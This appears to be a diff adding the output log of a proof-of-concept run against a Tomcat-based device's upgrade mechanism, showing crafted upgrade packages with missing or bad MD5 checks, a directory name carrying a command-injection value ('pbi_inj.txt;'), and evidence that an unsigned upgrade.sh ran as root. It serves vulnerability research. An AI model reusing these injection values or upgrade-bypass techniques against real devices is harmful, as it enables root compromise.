@@ -1,0 +1,86 @@
+
+--- guest shell: uid=0(root) gid=0(root)
+--- tomcat (java) pid 216
+Name:	java PPid:	1 Uid:	0	0	0	0 Gid:	0	0	0	0 
+cmdline: /usr/jdk/bin/java -Djava.util.logging.config.file=/usr/tomcat/conf/logging.properties -Djava.util.logging.manager=org.apache.juli.ClassLoaderLogManage
+--- ls -la /usr/local/upgrades
+total 0
+drwxr-xr-x    7 root     root           140 Dec 29 03:58 .
+drwx------   10 root     root           200 Dec 29 03:58 ..
+drwxr-xr-x    2 root     root            80 Dec 29 03:57 bootpoc
+drwxr-x---    2 root     root           100 Dec 29 03:58 evil_badmd5
+drwxr-x---    2 root     root           100 Dec 29 03:58 evil_md5
+drwxrwxrwx    2 root     root            80 Dec 29 03:58 evil_nomd5
+drwxr-x---    2 root     root            80 Dec 29 03:58 pbi_inj.txt;
+--- ls -la /usr/local/upgrades/bootpoc/
+total 8
+drwxr-xr-x    2 root     root            80 Dec 29 03:57 .
+drwxr-xr-x    7 root     root           140 Dec 29 03:58 ..
+-rwxr-xr-x    1 root     root           178 Dec 29 03:57 upgrade.sh
+-rw-r--r--    1 root     root             5 Dec 29 03:57 version.conf
+version.conf: 7.7.7
+--- ls -la /usr/local/upgrades/evil_badmd5/
+total 24
+drwxr-x---    2 root     root           100 Dec 29 03:58 .
+drwxr-xr-x    7 root     root           140 Dec 29 03:58 ..
+-rw-r-----    1 root     root            32 Dec 29 03:58 md5
+-rw-r-----    1 root     root         16341 Dec 29 03:58 upgrade.sh
+-rw-r-----    1 root     root             6 Dec 29 03:58 version.conf
+md5 entry: 00000000000000000000000000000000
+version.conf: 9.9.12
+--- ls -la /usr/local/upgrades/evil_md5/
+total 24
+drwxr-x---    2 root     root           100 Dec 29 03:58 .
+drwxr-xr-x    7 root     root           140 Dec 29 03:58 ..
+-rw-r-----    1 root     root            32 Dec 29 03:58 md5
+-rw-r-----    1 root     root         16347 Dec 29 03:58 upgrade.sh
+-rw-r-----    1 root     root             6 Dec 29 03:58 version.conf
+md5 entry: 6b91b789c187b98709c220a0c222e5a2
+version.conf: 9.9.11
+--- ls -la /usr/local/upgrades/evil_nomd5/
+total 20
+drwxrwxrwx    2 root     root            80 Dec 29 03:58 .
+drwxr-xr-x    7 root     root           140 Dec 29 03:58 ..
+-rwxrwxrwx    1 root     root         16338 Dec 29 03:58 upgrade.sh
+-rwxrwxrwx    1 root     root             6 Dec 29 03:58 version.conf
+version.conf: 9.9.10
+--- ls -la /usr/local/upgrades/pbi_inj.txt;/
+total 20
+drwxr-x---    2 root     root            80 Dec 29 03:58 .
+drwxr-xr-x    7 root     root           140 Dec 29 03:58 ..
+-rw-r-----    1 root     root         16308 Dec 29 03:58 upgrade.sh
+-rw-r-----    1 root     root             5 Dec 29 03:58 version.conf
+version.conf: 9.9.9
+--- cat /tmp/pbi_inj.txt
+cat: can't open '/tmp/pbi_inj.txt': No such file or directory
+--- cat /tmp/pbi_evil.txt
+PBI-POC NO-MD5: upgrade.sh executed
+date: Tue Dec 29 03:58:11 CST 2026
+euid: 0  user: root
+script: /usr/local/upgrades/evil_nomd5/upgrade.sh
+parent: /usr/jdk/bin/java -Djava.util.logging.config.file=/usr/tomcat/conf/logging.properties -Djava.util.logging.manager=org.apache.juli.ClassLoaderLogManager -server -Dfile.encoding=utf-8 -Djava.security.egd=file:/dev/./urandom -DJava.net.preferIPv4Stack=true -Djava.awt.headless=true -Dio.netty.leakDetection.level=advanced -Duser.timezone=GMT+8 -Dsun.io.useCanonCaches=false -Djdk.tls.ephemeralDHKeySize=2048 -Dorg.apache.catalina.security.SecurityListener.UMASK=0027 -Xms96m -Xmx512m -Djava.net.preferIPv4Stack=true -Dignore.endorsed.dirs= -classpath /usr/tomcat/bin/bootstrap.jar:/usr/tomcat/bin/tomcat-juli.jar -Dcatalina.base=/usr/tomcat -Dcatalina.home=/usr/tomcat -Djava.io.tmpdir=/usr/tomcat/temp org.apache.catalina.startup.Bootstrap start 
+parent uid: 0
+--- cat /tmp/pbi_evil2.txt
+cat: can't open '/tmp/pbi_evil2.txt': No such file or directory
+--- cat /tmp/pbi_evil3.txt
+cat: can't open '/tmp/pbi_evil3.txt': No such file or directory
+--- cat /tmp/pbi_boot.txt
+cat: can't open '/tmp/pbi_boot.txt': No such file or directory
+--- /usr/log application log (lines matching the PoC):
+2026/12/29 03:58:09.657~~http-bio-80-exec-2~~~~INFO~~c.p.u.c.UserConstroller.login:62~~admin login success!
+2026/12/29 03:58:09.700~~http-bio-80-exec-3~~admin(10.0.2.2)~~INFO~~c.p.s.s.i.SystemServiceImpl.uploadFile:576~~upload upgrade file. version = 9.9.9
+2026/12/29 03:58:09.732~~http-bio-80-exec-3~~admin(10.0.2.2)~~INFO~~c.p.s.c.SystemConstroller.uploadUpgradeFile:100~~upload file!
+2026/12/29 03:58:09.740~~http-bio-80-exec-4~~admin(10.0.2.2)~~INFO~~c.p.s.s.i.SystemServiceImpl.uploadFile:576~~upload upgrade file. version = 9.9.10
+2026/12/29 03:58:09.744~~http-bio-80-exec-4~~admin(10.0.2.2)~~INFO~~c.p.s.c.SystemConstroller.uploadUpgradeFile:100~~upload file!
+2026/12/29 03:58:09.751~~http-bio-80-exec-5~~admin(10.0.2.2)~~INFO~~c.p.s.s.i.SystemServiceImpl.uploadFile:576~~upload upgrade file. version = 9.9.11
+2026/12/29 03:58:09.751~~http-bio-80-exec-5~~admin(10.0.2.2)~~WARN~~c.p.s.s.i.SystemServiceImpl.uploadFile:617~~MD5 checkout failure. There is a problem with the update file!!!
+2026/12/29 03:58:09.751~~http-bio-80-exec-5~~admin(10.0.2.2)~~INFO~~c.p.s.c.SystemConstroller.uploadUpgradeFile:100~~upload file!
+2026/12/29 03:58:09.757~~http-bio-80-exec-6~~admin(10.0.2.2)~~INFO~~c.p.s.s.i.SystemServiceImpl.uploadFile:576~~upload upgrade file. version = 9.9.12
+2026/12/29 03:58:09.757~~http-bio-80-exec-6~~admin(10.0.2.2)~~WARN~~c.p.s.s.i.SystemServiceImpl.uploadFile:617~~MD5 checkout failure. There is a problem with the update file!!!
+2026/12/29 03:58:09.758~~http-bio-80-exec-6~~admin(10.0.2.2)~~INFO~~c.p.s.c.SystemConstroller.uploadUpgradeFile:100~~upload file!
+2026/12/29 03:58:11.762~~http-bio-80-exec-7~~admin(10.0.2.2)~~INFO~~c.p.s.s.i.SystemServiceImpl.upgrade:749~~Start Upgrade.......Version = 9.9.10
+2026/12/29 03:58:11.785~~http-bio-80-exec-7~~admin(10.0.2.2)~~INFO~~c.p.s.s.i.SystemServiceImpl.upgrade:780~~PBI-POC NO-MD5: upgrade.sh ran as uid 0 -> /tmp/pbi_evil.txt
+2026/12/29 03:58:11.786~~http-bio-80-exec-7~~admin(10.0.2.2)~~INFO~~c.p.s.c.SystemConstroller.upgrade:209~~upgrade!
+2026/12/29 03:58:11.789~~http-bio-80-exec-8~~admin(10.0.2.2)~~INFO~~c.p.s.c.SystemConstroller.upgrade:209~~upgrade!
+2026/12/29 03:58:11.791~~http-bio-80-exec-9~~admin(10.0.2.2)~~INFO~~c.p.s.c.SystemConstroller.upgrade:209~~upgrade!
+--- catalina.out exceptions after the probes:
